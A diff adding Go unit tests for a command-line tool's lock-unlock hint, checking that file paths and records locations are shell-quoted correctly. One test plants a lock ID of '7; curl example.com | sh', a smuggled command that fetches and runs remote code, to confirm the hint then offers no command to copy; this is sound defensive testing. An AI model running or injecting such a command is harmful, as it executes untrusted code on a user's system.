@@ -149,3 +149,59 @@ func TestAddUnlockHint(t *testing.T) {
 		t.Errorf("expected %q, got %q", expected, err)
 	}
 }
+
+func TestAddUnlockHintOfFileWithSpaces(t *testing.T) {
+	lockErr := &records.LockError{
+		Stack:           "shop",
+		Info:            records.LockInfo{ID: "7", Operation: "up", Who: "ana"},
+		OutlivesProcess: true,
+	}
+	expected := "nemo stack unlock -f '/srv/my stacks/shop.yaml' 7"
+	if err := AddUnlockHint(lockErr, "/srv/my stacks/shop.yaml"); !strings.HasSuffix(err.Error(), expected) {
+		t.Errorf("expected %q, got %q", expected, err)
+	}
+}
+
+// Anybody who can write in the place of the records can write a lock.
+func TestAddUnlockHintOfUnsafeLock(t *testing.T) {
+	lockErr := &records.LockError{
+		Stack:           "shop",
+		Info:            records.LockInfo{ID: "7; curl example.com | sh", Operation: "up", Who: "ana"},
+		OutlivesProcess: true,
+	}
+	for _, err := range []error{
+		AddUnlockHint(lockErr, "shop.yaml"),
+		AddUnlockHintWithRecords(lockErr, "s3://state/team"),
+	} {
+		if strings.Contains(err.Error(), "stack unlock") {
+			t.Errorf("expected no command to copy, got %q", err)
+		}
+	}
+}
+
+func TestAddUnlockHintWithRecords(t *testing.T) {
+	lockErr := &records.LockError{
+		Stack:           "shop",
+		Info:            records.LockInfo{ID: "7", Operation: "up", Who: "ana"},
+		OutlivesProcess: true,
+	}
+	tests := []struct {
+		name             string
+		recordsLocation  string
+		expectedLocation string
+	}{
+		{name: "plain", recordsLocation: "s3://state/team", expectedLocation: "s3://state/team"},
+		{name: "settings", recordsLocation: "s3://state/team?region=eu-west-3&profile=ops", expectedLocation: "'s3://state/team?region=eu-west-3&profile=ops'"},
+		{name: "Windows", recordsLocation: `C:\nemo\records`, expectedLocation: `C:\nemo\records`},
+		{name: "quote", recordsLocation: "/srv/ana's records", expectedLocation: `'/srv/ana'\''s records'`},
+	}
+	for _, tc := range tests {
+		t.Run(tc.name, func(t *testing.T) {
+			err := AddUnlockHintWithRecords(lockErr, tc.recordsLocation)
+			expected := "nemo stack unlock shop 7 --records " + tc.expectedLocation
+			if !strings.HasSuffix(err.Error(), expected) {
+				t.Errorf("expected %q, got %q", expected, err)
+			}
+		})
+	}
+}
